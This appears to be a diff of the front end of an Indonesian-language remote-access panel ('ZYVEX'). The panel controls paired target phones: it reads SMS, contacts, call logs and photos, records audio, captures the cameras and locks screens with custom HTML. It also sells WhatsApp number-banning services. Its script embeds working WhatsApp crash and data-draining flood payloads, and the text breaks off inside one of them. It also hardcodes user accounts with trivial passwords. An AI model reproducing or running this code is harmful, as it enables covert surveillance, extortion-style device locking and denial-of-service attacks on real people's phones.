+<div class="account-row"><span>Device ID</span><span id="detailDeviceId">-</span></div>
+<div class="account-row"><span>Model</span><span id="detailDeviceModel">-</span></div>
+<div class="account-row"><span>Android</span><span id="detailDeviceAndroid">-</span></div>
+<div class="account-row"><span>Baterai</span><span id="detailDeviceBattery">-</span></div>
+<div class="account-row"><span>Status</span><span id="detailDeviceStatus">-</span></div>
+<div class="account-row"><span>Last Seen</span><span id="detailDeviceLastSeen">-</span></div>
+</div>
+<div class="sec-title"><i class="fa-solid fa-envelope"></i> Data SMS & Kontak</div>
+<div class="quick-grid" style="margin-top:10px">
+<a class="quick-card qc-blue" onclick="cmdAction('list_sms')"><div><div class="qc-title">Lihat SMS</div><div class="qc-sub">Baca inbox</div></div><div class="quick-card-icon"><i class="fa-solid fa-envelope"></i></div></a>
+<a class="quick-card qc-green" onclick="cmdAction('list_contacts')"><div><div class="qc-title">Kontak</div><div class="qc-sub">Daftar</div></div><div class="quick-card-icon"><i class="fa-solid fa-address-book"></i></div></a>
+<a class="quick-card qc-red" onclick="cmdAction('list_call_log')"><div><div class="qc-title">Call Log</div><div class="qc-sub">Riwayat</div></div><div class="quick-card-icon"><i class="fa-solid fa-phone"></i></div></a>
+<a class="quick-card qc-purple" onclick="cmdAction('list_gallery')"><div><div class="qc-title">Galeri</div><div class="qc-sub">Foto</div></div><div class="quick-card-icon"><i class="fa-solid fa-images"></i></div></a>
+</div>
+<div class="sec-title" style="margin-top:14px"><i class="fa-solid fa-sliders"></i> Kontrol Perangkat</div>
+<div class="quick-grid" style="margin-top:10px">
+<a class="quick-card qc-red" onclick="cmdAction('lock_screen')"><div><div class="qc-title">Kunci Layar</div></div><div class="quick-card-icon"><i class="fa-solid fa-lock"></i></div></a>
+<a class="quick-card qc-yellow" onclick="cmdAction('screen_off')"><div><div class="qc-title">Matikan Layar</div></div><div class="quick-card-icon"><i class="fa-solid fa-power-off"></i></div></a>
+<a class="quick-card qc-green" onclick="cmdAction('vibrate')"><div><div class="qc-title">Getar 2s</div></div><div class="quick-card-icon"><i class="fa-solid fa-mobile-screen-button"></i></div></a>
+<a class="quick-card qc-purple" onclick="cmdAction('vibrate_loop')"><div><div class="qc-title">Getar Loop</div></div><div class="quick-card-icon"><i class="fa-solid fa-wave-square"></i></div></a>
+<a class="quick-card qc-yellow" onclick="cmdAction('vibrate_stop')"><div><div class="qc-title">Stop Getar</div></div><div class="quick-card-icon"><i class="fa-solid fa-stop"></i></div></a>
+<a class="quick-card qc-red" onclick="cmdAction('alert_sound')"><div><div class="qc-title">Sirene</div></div><div class="quick-card-icon"><i class="fa-solid fa-bullhorn"></i></div></a>
+<a class="quick-card qc-blue" onclick="cmdAction('screenshot')"><div><div class="qc-title">Screenshot</div></div><div class="quick-card-icon"><i class="fa-solid fa-camera"></i></div></a>
+<a class="quick-card qc-green" onclick="cmdAction('record_audio')"><div><div class="qc-title">Rekam 10s</div></div><div class="quick-card-icon"><i class="fa-solid fa-microphone"></i></div></a>
+<a class="quick-card qc-purple" onclick="cmdAction('camera_front')"><div><div class="qc-title">Kamera Depan</div></div><div class="quick-card-icon"><i class="fa-solid fa-camera-rotate"></i></div></a>
+<a class="quick-card qc-blue" onclick="cmdAction('camera_back')"><div><div class="qc-title">Kamera Belakang</div></div><div class="quick-card-icon"><i class="fa-solid fa-camera"></i></div></a>
+</div>
+<div class="sec-title" style="margin-top:14px"><i class="fa-solid fa-image"></i> Ubah Wallpaper</div>
+<div class="admin-box" style="margin-top:10px">
+<label class="admin-label">URL Gambar</label>
+<input type="text" id="wallpaperUrlInput" class="admin-input" placeholder="https://contoh.com/gambar.jpg">
+<button class="admin-btn" onclick="setWallpaperRemote()" style="background:var(--blue);color:#fff"><i class="fa-solid fa-image"></i> Kirim ke Target</button>
+</div>
+<div class="sec-title" style="margin-top:14px"><i class="fa-solid fa-lock"></i> Lock Custom HTML</div>
+<div class="admin-box" style="margin-top:10px">
+<textarea id="lockHtmlInput" class="admin-input" placeholder="<html><body><h1>HP TERKUNCI</h1></body></html>"></textarea>
+<button class="admin-btn" onclick="sendLockHtml()" style="background:var(--red);color:#fff"><i class="fa-solid fa-lock"></i> Kunci HP</button>
+<button class="admin-btn" onclick="unlockRemote()" style="background:var(--green);color:#fff"><i class="fa-solid fa-unlock"></i> Matikan Lock</button>
+</div>
+<button class="admin-btn" onclick="deleteDevice()" style="margin-top:16px;background:var(--red);color:#fff"><i class="fa-solid fa-trash"></i> Hapus Device Ini</button>
+</div>
+</div>
+
+<div id="screenPairing" class="screen">
+<div class="topbar"><div class="brand"><i class="fa-solid fa-qrcode"></i> PAIRING CODE</div><div class="actions"><button class="icon-btn" onclick="show('dashboard')">←</button></div></div>
+<div class="wrap">
+<div class="id-card">
+<div class="id-label"><span style="width:8px;height:8px;border-radius:50%;background:var(--green);border:1.5px solid #000;display:inline-block"></span> Device ID Kamu</div>
+<div class="id-value" id="myDeviceId2">-</div>
+<button class="copy-btn" onclick="copyPairingId()"><i class="fa-solid fa-copy"></i> Salin Pairing Code</button>
+<div class="hint">Salin ID di atas, lalu tempel di <strong style="color:var(--yellow)">APK Target</strong> untuk menghubungkan pairing code.</div>
+</div>
+</div>
+</div>
+
+<div id="mediaModal"><div class="media-box"><h3 id="mediaTitle">Menunggu Hasil</h3><div class="media-preview" id="mediaPreview"><div class="placeholder">Menunggu data...</div></div><div class="media-btn-row"><button class="save-btn" onclick="saveMedia()"><i class="fa-solid fa-download"></i> Simpan</button><button onclick="closeMedia()"><i class="fa-solid fa-xmark"></i> Tutup</button></div></div></div>
+<div id="smsModal"><div class="media-box"><h3 id="smsTitle"><i class="fa-solid fa-envelope"></i> Data</h3><div id="smsContent"><div class="placeholder" style="color:var(--ink-soft);text-align:center;padding:24px;font-weight:700">Memuat data...</div></div><div class="media-btn-row" style="margin-top:14px"><button onclick="closeSms()"><i class="fa-solid fa-xmark"></i> Tutup</button></div></div></div>
+<div class="toast" id="toast"></div>
+
+<div id="screenKelola" class="screen">
+<div class="topbar" style="background:#0f172a;border-bottom:1px solid #1e293b"><div class="brand" style="color:#e2e8f0">ZYVEX</div><div class="actions"><button class="icon-btn" style="background:#1e293b;border:none;color:#94a3b8" onclick="show('dashboard')">←</button></div></div>
+<div class="wrap" style="padding-top:20px">
+<div class="tech-card" style="display:flex;justify-content:space-between;align-items:center" onclick="show('acc')"><div><div class="tech-title" style="margin:0;color:#60a5fa">LIHAT STATUS PENDING</div><div style="font-size:11px;color:#64748b;margin-top:4px">Cek akun yang nunggu ACC Dev Utama</div></div><i class="fa-solid fa-chevron-right" style="color:#3b82f6"></i></div>
+<div class="tech-card" style="display:flex;justify-content:space-between;align-items:center"><div class="tech-title" style="margin:0;color:#60a5fa">ROLE ANDA:</div><div id="techRole" style="font-size:11px;padding:4px 12px;border-radius:20px;background:rgba(236,72,153,0.2);color:#f472b6;font-weight:900">MEMBER</div></div>
+<div class="tech-card" style="display:flex;justify-content:space-between;align-items:center"><div class="tech-title" style="margin:0;color:#60a5fa">TOTAL ALL USER:</div><div id="techTotal" style="font-size:16px;font-weight:900;color:#fff">0</div></div>
+<div class="tech-card" style="display:flex;justify-content:space-between;align-items:center"><div class="tech-title" style="margin:0;color:#60a5fa">DEV UTAMA:</div><div id="techDevCount" style="font-size:13px;font-weight:900;color:#facc15">0/3</div></div>
+<div class="tech-card"><div class="tech-title" style="color:#60a5fa"><i class="fa-solid fa-chart-simple"></i> DAFTAR AKUN PER ROLE</div><div id="techRoleStats" style="display:flex;flex-wrap:wrap;gap:8px"></div></div>
+<div class="tech-card" id="techCreateBox">
+<div class="tech-title" style="color:#60a5fa"><i class="fa-solid fa-user-plus"></i> DATA AKUN BARU</div>
+<label style="font-size:11px;color:#94a3b8;margin-bottom:4px;display:block">Username</label>
+<input class="tech-input" id="tUser" placeholder="Masukkan username">
+<label style="font-size:11px;color:#94a3b8;margin-bottom:4px;display:block">Password</label>
+<input class="tech-input" id="tPass" type="text" placeholder="Masukkan password">
+<label style="font-size:11px;color:#94a3b8;margin-bottom:4px;display:block">Keterangan (Opsional)</label>
+<input class="tech-input" id="tNote" placeholder="Contoh: min acc buyer ku">
+<div class="tech-title" style="color:#60a5fa;margin-top:16px"><i class="fa-solid fa-shield-halved"></i> PILIH ROLE</div>
+<div class="tech-role-grid" id="techRoleSelect"></div>
+<div class="tech-title" style="color:#60a5fa;margin-top:8px"><i class="fa-solid fa-image"></i> BUKTI TF (WAJIB)</div>
+<input type="file" id="tProof" accept="image/*" style="width:100%;padding:10px;background:#0f172a;border:1px solid #1e293b;border-radius:8px;color:#94a3b8;font-size:11px;margin-bottom:10px">
+<img id="tProofPreview" style="display:none;width:100%;border-radius:10px;margin-bottom:10px;border:1px solid #1e293b">
+<div class="tech-title" style="color:#60a5fa"><i class="fa-solid fa-clock"></i> DURASI MASA AKTIF</div>
+<div style="display:flex;gap:8px;margin-bottom:16px">
+<div class="tech-role-btn active" onclick="setTechMasa(30,this)">30 HARI</div>
+<div class="tech-role-btn" onclick="setTechMasa(100,this)">100 HARI</div>
+<div class="tech-role-btn" onclick="setTechMasa(0,this)">PERMANEN</div>
+</div>
+<button class="tech-btn" onclick="techBuatAkun()">+ BUAT AKUN (PENDING)</button>
+<div id="techCreateMsg" style="color:#4ade80;font-size:12px;font-weight:700;text-align:center;margin-top:10px"></div>
+</div>
+<div class="tech-card" style="border-color:rgba(220,38,38,0.3)">
+<div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:12px"><div class="tech-title" style="color:#ef4444;margin:0"><i class="fa-solid fa-trash"></i> DELETE USER</div><div style="font-size:9px;color:#ef4444;border:1px solid #ef4444;padding:2px 6px;border-radius:4px">DEV UTAMA ONLY</div></div>
+<div style="display:flex;gap:8px"><input class="tech-input" id="tDeleteUser" placeholder="Masukkan username" style="margin:0"><button class="tech-btn tech-btn-red" style="width:100px;padding:0" onclick="techHapusAkun()">HAPUS</button></div>
+<div id="techDeleteMsg" style="color:#f87171;font-size:12px;font-weight:700;text-align:center;margin-top:10px"></div>
+</div>
+<div class="tech-card"><div class="tech-title" style="color:#60a5fa"><i class="fa-solid fa-magnifying-glass"></i> CARI USERNAME</div><input class="tech-input" id="tSearch" placeholder="Ketik username..." oninput="renderTechList()" style="margin:0"></div>
+<div class="tech-card"><div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:12px"><div class="tech-title" style="color:#60a5fa;margin:0"><i class="fa-solid fa-list"></i> DAFTAR USER</div><div id="techListCount" style="font-size:10px;color:#64748b">0 user</div></div><div id="techUserList"></div></div>
+</div>
+</div>
+
+<div id="screenChat" class="screen"><div class="topbar"><div class="brand">💬 CHAT GLOBAL</div><div class="actions"><button class="icon-btn" onclick="show('dashboard')">←</button></div></div><div class="wrap"><div class="card"><div class="sec-title">Chat Semua Role</div><div class="chat-box" id="chatBox"></div><div style="display:flex;gap:8px;margin-top:12px"><input class="inp" id="chatInput" placeholder="Ketik pesan..." onkeydown="if(event.key==='Enter') kirimChat()" style="border-radius:999px"><button class="btn btn-blue" style="width:60px;border-radius:999px;padding:0" onclick="kirimChat()">➤</button></div><div style="display:flex;gap:8px;margin-top:10px"><button class="small" style="flex:1;background:var(--card-soft);color:#fff" onclick="renderChat()">🔄 Refresh</button><button class="small" style="flex:1;background:var(--red);color:#fff" onclick="hapusChat()">🗑️ Hapus (Dev Utama)</button></div></div></div></div>
+
+<div id="screenNotif" class="screen"><div class="topbar"><div class="brand">🔔 NOTIFIKASI</div><div class="actions"><button class="icon-btn" onclick="show('dashboard')">←</button></div></div><div class="wrap"><div class="card"><div class="sec-title">All Notifikasi</div><div style="display:flex;gap:8px;margin:12px 0"><button class="small" style="flex:1;background:var(--blue);color:#fff" onclick="buatNotifContoh()">🧪 Tes</button><button class="small" style="flex:1;background:var(--card-soft);color:#fff" onclick="tandaiSemuaDibaca()">✅ Dibaca</button><button class="small" style="flex:1;background:var(--red);color:#fff" onclick="hapusSemuaNotif()">🗑️ Hapus</button></div><div id="notifList"></div></div></div></div>
+
+<div id="screenAcc" class="screen"><div class="topbar"><div class="brand">🔔 ACC AKUN</div><div class="actions"><button class="icon-btn" onclick="show('dashboard')">←</button></div></div><div class="wrap"><div class="card"><div class="sec-title">ACC Akun • Dev Utama Only</div><p style="font-size:11px;color:#aaa;margin-top:6px">Cek bukti TF sebelum ACC.</p><div id="pendingList" style="margin-top:12px"></div></div></div></div>
+
+<div id="screenProfil" class="screen"><div class="topbar"><div class="brand">📸 PROFIL & TEMA</div><div class="actions"><button class="icon-btn" onclick="show('dashboard')">←</button></div></div><div class="wrap"><div class="card"><div class="sec-title">Foto Profil</div><p style="font-size:12px;color:#aaa;margin-top:8px">Login sebagai <b id="profilUserText" style="color:#fff">-</b></p><div style="text-align:center;margin:12px 0"><div class="pc-avatar" id="profilAvatarBig" style="width:100px;height:100px;margin:auto"><img src="https://files.catbox.moe/9s1rqb.jpg"></div></div><input type="file" id="profilFotoInput" accept="image/*" onchange="gantiFotoProfil(this)" style="width:100%;background:#222;color:#fff;border:1px solid #555;border-radius:10px;padding:10px"><img id="profilPreview" style="display:none;width:100%;border-radius:12px;margin-top:10px"><div id="profilOk" style="text-align:center;color:#86efac;font-size:12px;margin-top:8px"></div><button class="btn btn-blue" style="margin-top:10px" onclick="simpanFotoProfil()">📸 Simpan Foto</button><button class="btn btn-ghost" style="margin-top:10px" onclick="hapusFotoProfil()">🗑️ Hapus Foto</button><div class="sec-title" style="margin-top:16px">🎨 Ganti Tema</div><div style="display:grid;grid-template-columns:1fr 1fr 1fr;gap:8px;margin-top:10px"><div class="theme-opt" data-theme="pirate" onclick="setTheme('pirate')">🏴‍☠️<br><b style="font-size:11px">Pirate</b></div><div class="theme-opt" data-theme="dark" onclick="setTheme('dark')">🌑<br><b style="font-size:11px">Dark</b></div><div class="theme-opt" data-theme="pink" onclick="setTheme('pink')">💖<br><b style="font-size:11px">Pink</b></div></div></div></div></div>
+
+<div id="screenPass" class="screen"><div class="topbar"><div class="brand">🔑 GANTI PASSWORD</div><div class="actions"><button class="icon-btn" onclick="show('dashboard')">←</button></div></div><div class="wrap"><div class="card"><div class="sec-title">Ganti Password</div><label class="login-label">Password Lama</label><input class="inp" id="oldPass" type="password"><label class="login-label">Password Baru</label><input class="inp" id="newPass" type="password"><label class="login-label">Ulangi</label><input class="inp" id="newPass2" type="password"><div id="gantiError" style="color:#fca5a5;text-align:center;font-size:12px;margin-top:10px"></div><div id="gantiOk" style="color:#86efac;text-align:center;font-size:12px;margin-top:10px"></div><button class="btn btn-blue" style="margin-top:12px" onclick="doGantiPassword()">🔑 Simpan</button></div></div></div>
+
+<div id="screenHistory" class="screen"><div class="topbar"><div class="brand">📜 RIWAYAT</div><div class="actions"><button class="icon-btn" onclick="show('dashboard')">←</button></div></div><div class="wrap"><div class="card"><div class="sec-title">Riwayat Ban / Unban</div><input class="inp" id="histSearch" placeholder="🔍 Cari nomor..." oninput="renderHistory()" style="margin-top:10px"><div style="display:flex;gap:6px;margin-top:10px"><button class="small" style="flex:1;background:#333;color:#fff" onclick="setHistFilter('ALL')">Semua</button><button class="small" style="flex:1;background:var(--red);color:#fff" onclick="setHistFilter('BAN')">Ban</button><button class="small" style="flex:1;background:var(--green);color:#fff" onclick="setHistFilter('UNBAN')">Unban</button></div><div id="histList" style="margin-top:12px"></div><button class="btn btn-ghost" style="margin-top:10px" onclick="clearHistory()">🗑️ Hapus</button></div></div></div>
+
+<div id="screenCek" class="screen"><div class="topbar"><div class="brand">🔍 CEK NOMOR</div><div class="actions"><button class="icon-btn" onclick="show('dashboard')">←</button></div></div><div class="wrap"><div class="card"><div class="sec-title">🔍 Cek Status Nomor</div><input class="inp" id="cekNomorInput" placeholder="62812xxxxxxx" inputmode="numeric" style="margin-top:10px"><button class="btn btn-blue" style="margin-top:12px" onclick="cekNomor()">🔍 CEK</button><div id="cekResult" style="margin-top:12px"></div></div></div></div>
+
+<div id="screenBan" class="screen"><div class="topbar"><div class="brand">🚫 BAN NOMOR</div><div class="actions"><button class="icon-btn" onclick="show('dashboard')">←</button></div></div><div class="wrap"><div class="card"><div class="sec-title">🎯 Target</div><input class="inp" id="banNumber" placeholder="62812xxxxxxx" inputmode="numeric" style="margin-top:10px"><button class="btn btn-red" id="sendBug" style="margin-top:12px" onclick="startBan()">🚀 START BAN</button><div id="banResult" style="display:none;text-align:center;margin-top:10px">MENGIRIM...</div><div class="logbox" id="banLog" style="margin-top:12px">Belum ada log...</div></div></div></div>
+
+<div id="screenUnban" class="screen"><div class="topbar"><div class="brand">🛡️ UNBAN NOMOR</div><div class="actions"><button class="icon-btn" onclick="show('dashboard')">←</button></div></div><div class="wrap"><div class="card"><div class="sec-title">🎯 Nomor</div><input class="inp" id="unbanNumber" placeholder="62812xxxxxxx" inputmode="numeric" style="margin-top:10px"><textarea class="inp" id="unbanAlasan" rows="3" placeholder="Alasan..." style="margin-top:10px"></textarea><button class="btn btn-green" style="margin-top:12px" onclick="startUnban()">🛡️ Kirim</button><div class="logbox" id="unbanLog" style="margin-top:12px">Belum ada log...</div></div></div></div>
+
+<div id="screenBadak" class="screen"><div class="topbar"><div class="brand">🦏 BADAK WA</div><div class="actions"><button class="icon-btn" onclick="show('dashboard')">←</button></div></div><div class="wrap"><div class="card"><div class="sec-title">🎯 Target</div><input class="inp" id="badakNumber" placeholder="62812xxxxxxx" inputmode="numeric" style="margin-top:10px"><div style="display:flex;gap:8px;margin-top:10px"><button class="small" id="btnBadakBiasa" style="flex:1;background:var(--purple);color:#fff" onclick="selectBadakType('WA Biasa',this)">WA Biasa</button><button class="small" id="btnBadakBisnis" style="flex:1;background:#333;color:#fff" onclick="selectBadakType('WA Bisnis',this)">WA Bisnis</button></div><button class="btn btn-purple" style="margin-top:12px;background:var(--purple);color:#fff" onclick="startBadak()">🦏 PASANG</button><div class="logbox" id="badakLog" style="margin-top:12px">Belum ada log...</div></div></div></div>
+
+<div id="screenKalkulator" class="screen"><div class="topbar"><div class="brand">🧮 KALKULATOR</div><div class="actions"><button class="icon-btn" onclick="show('dashboard')">←</button></div></div><div class="wrap"><div class="card"><div class="sec-title">🧮 Kalkulator Harga</div><label class="login-label">Jumlah Ban (Rp 15.000)</label><input class="inp" id="calcBan" type="number" value="1" oninput="hitungKalkulator()"><label class="login-label">Jumlah Unban (Rp 20.000)</label><input class="inp" id="calcUnban" type="number" value="0" oninput="hitungKalkulator()"><div style="background:#1a1a00;border:2px solid var(--yellow);border-radius:14px;padding:14px;margin-top:14px;text-align:center"><div style="font-size:11px;color:#aaa">TOTAL</div><div id="calcTotal" style="font-size:22px;font-weight:900;color:var(--yellow);margin-top:4px">Rp 15.000</div><div id="calcDetail" style="font-size:11px;color:#aaa;margin-top:4px">1x Ban • 0x Unban</div></div></div></div></div>
+
+<script>
+const FB="https://rat-a2587-default-rtdb.asia-southeast1.firebasedatabase.app";
+async function fbGet(p){try{const r=await fetch(`${FB}/${p}.json`);return await r.json()}catch(e){return null}}
+async function fbSet(p,d){try{const r=await fetch(`${FB}/${p}.json`,{method:'PUT',headers:{'Content-Type':'application/json'},body:JSON.stringify(d)});return await r.json()}catch(e){return null}}
+async function fbUpdate(p,d){try{const r=await fetch(`${FB}/${p}.json`,{method:'PATCH',headers:{'Content-Type':'application/json'},body:JSON.stringify(d)});return await r.json()}catch(e){return null}}
+async function fbDelete(p){try{const r=await fetch(`${FB}/${p}.json`,{method:'DELETE'});return await r.json()}catch(e){return null}}
+function genHomeId(){return 'ZYVEX-'+Math.random().toString(36).substring(2,6).toUpperCase()}
+
+// ==== DATABASE ZYVEX BARU (v6 - CLEAN) ====
+let defaultUsers={
+"yanz":{"pw":"1","role":"DEVELOPER UTAMA","by":"SYSTEM","status":"ACTIVE","trxFoto":"","online":true,"avatar":"","masa":0,"expired":0,"locked":true},
+"hanz":{"pw":"1","role":"DEVELOPER UTAMA","by":"SYSTEM","status":"ACTIVE","trxFoto":"","online":true,"avatar":"","masa":0,"expired":0,"locked":true},
+"fanz":{"pw":"1","role":"DEVELOPER UTAMA","by":"SYSTEM","status":"ACTIVE","trxFoto":"","online":true,"avatar":"","masa":0,"expired":0,"locked":true},
+"VERTAA":{"pw":"12","role":"VIP","by":"SYSTEM","status":"ACTIVE","trxFoto":"","online":false,"avatar":"","masa":0,"expired":0,"locked":false},
+"ucok":{"pw":"bamboo","role":"DEVELOPER","by":"SYSTEM","status":"ACTIVE","trxFoto":"","online":false,"avatar":"","masa":0,"expired":0,"locked":false},
+"fanzXcoli":{"pw":"1","role":"ADMIN","by":"SYSTEM","status":"ACTIVE","trxFoto":"","online":false,"avatar":"","masa":0,"expired":0,"locked":false},
+"han":{"pw":"1","role":"DEVELOPER","by":"SYSTEM","status":"ACTIVE","trxFoto":"","online":false,"avatar":"","masa":0,"expired":0,"locked":false},
+"XYZHOO":{"pw":"HIHU","role":"MEMBER","by":"SYSTEM","status":"ACTIVE","trxFoto":"","online":false,"avatar":"","masa":0,"expired":0,"locked":false},
+"furina":{"pw":"furina1234","role":"MEMBER","by":"SYSTEM","status":"ACTIVE","trxFoto":"","online":false,"avatar":"","masa":0,"expired":0,"locked":false}
+};
+
+let savedUsers=JSON.parse(localStorage.getItem('zyvex_users_v6')||'{}');
+Object.keys(defaultUsers).forEach(u=>{
+  if(!savedUsers[u]) savedUsers[u]=defaultUsers[u];
+  else{
+    if(defaultUsers[u].locked){
+      savedUsers[u].role="DEVELOPER UTAMA";
+      savedUsers[u].status="ACTIVE";
+      savedUsers[u].locked=true;
+      if(!savedUsers[u].pw) savedUsers[u].pw=defaultUsers[u].pw;
+    }
+  }
+  if(!savedUsers[u].homeId) savedUsers[u].homeId=genHomeId();
+});
+let users=savedUsers;
+localStorage.setItem('zyvex_users_v6',JSON.stringify(users));
+
+let currentUser=localStorage.getItem('zyvex_session')||null;
+let trxFotoData='',profilFotoTemp='',proofFotoTemp='';
+let historyData=JSON.parse(localStorage.getItem('zyvex_history')||'[]');
+let announcements=JSON.parse(localStorage.getItem('zyvex_announcements')||'[]');
+let notifs=JSON.parse(localStorage.getItem('zyvex_notifs')||'[]');
+let chats=JSON.parse(localStorage.getItem('zyvex_chat')||'[]');
+let senders=JSON.parse(localStorage.getItem('zyvex_senders')||'{"global":[], "private":{}}');
+let currentSenderTab='private';
+let selectedBugSenderType='private';
+let lastChatSeen=parseInt(localStorage.getItem('zyvex_chat_seen')||'0');
+let histFilter='ALL';const PRICE={BAN:15000,UNBAN:20000};
+let badakTypeSelected='WA Biasa';
+let techSelectedRole='MEMBER';
+let techSelectedMasa=30;
+let currentBugwaTab='nomor';
+let serverOn = true;
+let toastTimeout;
+
+// ==== ROLE SYSTEM ====
+const LOGIN_ROLES=['DEVELOPER UTAMA','DEVELOPER','ALL AKSES','XVIP','VVIP','OWNER','MODERATOR','PARTNER','ADMIN','RESELLER','VIP','MEMBER'];
+function canLoginRole(r){return LOGIN_ROLES.includes(r)}
+const ROLE_RULES={
+  'DEVELOPER UTAMA':['MEMBER','VIP','RESELLER','ADMIN','PARTNER','MODERATOR','OWNER','VVIP','XVIP','ALL AKSES','DEVELOPER'],
+  'DEVELOPER':      ['MEMBER','VIP','RESELLER','ADMIN','PARTNER','MODERATOR','OWNER','VVIP','XVIP','ALL AKSES'],
+  'ALL AKSES':      ['MEMBER','VIP','RESELLER','ADMIN','PARTNER','MODERATOR','OWNER','VVIP','XVIP'],
+  'XVIP':           ['MEMBER','VIP','RESELLER','ADMIN','PARTNER','MODERATOR','VVIP'],
+  'VVIP':           ['MEMBER','VIP','RESELLER','ADMIN','PARTNER','MODERATOR'],
+  'OWNER':          ['MEMBER','VIP','RESELLER','ADMIN','PARTNER'],
+  'MODERATOR':      ['MEMBER','VIP','RESELLER'],
+  'PARTNER':        ['MEMBER','VIP','RESELLER'],
+  'ADMIN':          ['MEMBER','VIP','RESELLER'],
+  'RESELLER':       ['MEMBER'],
+  'VIP':            [],
+  'MEMBER':         []
+};
+function canCreateRole(creatorRole, targetRole){
+  if(creatorRole === 'DEVELOPER UTAMA'){
+    // Cuma yanz yang bisa buat DEVELOPER dan DEVELOPER UTAMA
+    if(targetRole === 'DEVELOPER UTAMA' || targetRole === 'DEVELOPER') {
+        return currentUser === 'yanz';
+    }
+    return true;
+  }
+  return (ROLE_RULES[creatorRole]||[]).includes(targetRole);
+}
+const ROLE_DISPLAY={
+  'DEVELOPER UTAMA':'DEV UTAMA','DEVELOPER':'DEVELOPER','ALL AKSES':'ALL AKSES','XVIP':'XVIP','VVIP':'VVIP','OWNER':'OWNER','MODERATOR':'MODERATOR','PARTNER':'PARTNER','ADMIN':'ADMIN','RESELLER':'RESELLER','VIP':'VIP','MEMBER':'MEMBER'
+};
+const ALL_ROLES=['MEMBER','VIP','RESELLER','ADMIN','PARTNER','MODERATOR','OWNER','VVIP','XVIP','ALL AKSES','DEVELOPER','DEVELOPER UTAMA'];
+
+// ==== PAYLOADS ====
+const bugwaPayloadsNomor = [
+{id:'freeze_chat',name:'FREEZE CHAT',tag:'NEW',tagColor:'#ef4444',bg:'linear-gradient(135deg,#b91c1c,#ef4444)'},
+{id:'sedot_kuota',name:'SEDOT KUOTA',tag:'GANASZ',tagColor:'#f59e0b',bg:'linear-gradient(135deg,#d97706,#fbbf24)'},
+{id:'delay_uix',name:'DELAY UI X FREEZE',tag:'GACOR',tagColor:'#22c55e',bg:'linear-gradient(135deg,#059669,#34d399)'},
+{id:'blankxdelay',name:'BLANK X DELAY',tag:'NEW',tagColor:'#ef4444',bg:'linear-gradient(135deg,#7e22ce,#a855f7)'}
+];
+
+const bugwaPayloadsGB = [
+{id:'blank_click_gb',name:'BLANK CLICK GB',tag:'GANASZ',tagColor:'#22c55e',bg:'linear-gradient(135deg,#0284c7,#38bdf8)'}
+];
+
+const bugScripts = {
+freeze_chat: `async function pemulatryaja(sock, target) {
+  const zxz = {
+    viewOnceMessage: {
+      message: {
+        interactiveMessage: {
+          header: {
+            imageMessage: {
+              url: "https://mmg.whatsapp.net/v/t62...",
+              mimetype: "image/jpeg",
+              fileSha256: "7rOXceVPuGvMTfHN7VXURYOQV2ZmzxQ4xZ6cLM2JNPA=",
+              fileLength: 9999999999999,
+              height: 99999999,
+              width: 99999999,
+              mediaKey: "oohdpzQ3uCjBvJWx+2VmRj4bWsCiTvrpUftezu27bs4=",
+              fileEncSha256: "IT6Goux9voqfI50TST8rtFY9iVmxZenRz55JXZpAR2g=",
+              directPath: "/v/t62.36145-24/705860036...",
+              mediaKeyTimestamp: 9999,
+              jpegThumbnail: null
+            }
+          },
+          body: {
+            text: "pemula mas¡?"
+          },
+          nativeFlowMessage: {
+            buttons: [
+              {
+                name: "cta_call",
+                buttonParamsJson: JSON.stringify({
+                  display_text: "ꦽ".repeat(150000),
+                  phone_number: "00000000000000"
+                })
+              }
+            ],
+            version: 3
+          }
+        }
+      }
+    }
+  };
+
+  const zxzmsg = generateWAMessageFromContent(target, zxz, {});
+
+  await sock.relayMessage(target, zxzmsg.message, {
+    participant: target,
+    messageId: zxzmsg.key.id
+  });
+}`,
+
+blank_click_gb: `async function pemulatryaja(sock, groupJid) {
+  const zxz = {
+    interactiveMessage: {
+      header: {
+        imageMessage: {
+          url: "https://mmg.whatsapp.net/v/t62...",
+          mimetype: "image/jpeg",
+          fileSha256: "7rOXceVPuGvMTfHN7VXURYOQV2ZmzxQ4xZ6cLM2JNPA=",
+          fileLength: 9999999999999,
+          height: 99999999,
+          width: 99999999,
+          mediaKey: "oohdpzQ3uCjBvJWx+2VmRj4bWsCiTvrpUftezu27bs4=",
+          fileEncSha256: "IT6Goux9voqfI50TST8rtFY9iVmxZenRz55JXZpAR2g=",
+          directPath: "/v/t62.36145-24/705860036...",
+          mediaKeyTimestamp: 9999,
+          jpegThumbnail: null
+        }
+      },
+      body: {
+        text: "pemula mas¡?"
+      },
+      nativeFlowMessage: {
+        buttons: [
+          {
+            name: "cta_call",
+            buttonParamsJson: JSON.stringify({
+              display_text: "ꦽ".repeat(150000),
+              phone_number: "00000000000000"
+            })
+          }
+        ],
+        version: 3
+      }
+    }
+  };
+
+  const zxzmsg = generateWAMessageFromContent(groupJid, zxz, {});
+
+  await sock.relayMessage(groupJid, zxzmsg.message, {
+    participant: groupJid,
+    messageId: zxzmsg.key.id
+  });
+}`,
+
+sedot_kuota: `async function sedotknenen(sock, target) {
+  try {
+    const extremeBuffer = Buffer.alloc(1024 * 1024 * 10); 
+
+    for (let i = 0; i < 500; i++) {
+      await sock.sendMessage(target, {
+        audio: extremeBuffer,
+        mimetype: "audio/ogg; codecs=opus",
+        ptt: true,
+        contextInfo: {
+          externalAdReply: {
+            title: "RXT X ZYVEX : DATA_BLAST_V1",
+            body: " STREAMING ACTIVE",
+            mediaType: 2,
+            thumbnail: extremeBuffer.slice(0, 50000),
+            sourceUrl: "https://rxt-miyabi.com"
+          }
+        }
+      });
+
+      await sock.sendMessage(target, {
+        document: extremeBuffer,
+        mimetype: "application/octet-stream",
+        fileName: \`RXT_ZYVEX_Exploit_\${Math.random()}.bin\`,
+        fileLength: 5368709120,
+        caption: "RXT X Miyabi Heavy Stream"
+      }, { ephemeralExpiration: 604800 });
+
+      await sock.relayMessage(target, {
+        groupStatusMessageV2: {
+          message: {
+            stickerMessage: {
+              url: "https://mmg.whatsapp.net/o1/v/t24/f2/m238/AQMjSEi_8Zp9a6pql7PK_-BrX1UOeYSAHz8-80VbNFep78GVjC0AbjTvc9b7tYIAaJXY2dzwQgxcFhwZENF_xgII9xpX1GieJu_5p6mu6g",
+              fileLength: "100000000",
+              mimetype: "image/webp",
+              contextInfo: {
+                mentionedJid: Array.from({ length: 1000 }, (_, r) => \`\${r}@s.whatsapp.net\`),
+                isForwarded: true,
+                forwardingScore: 999
+              }
+            }
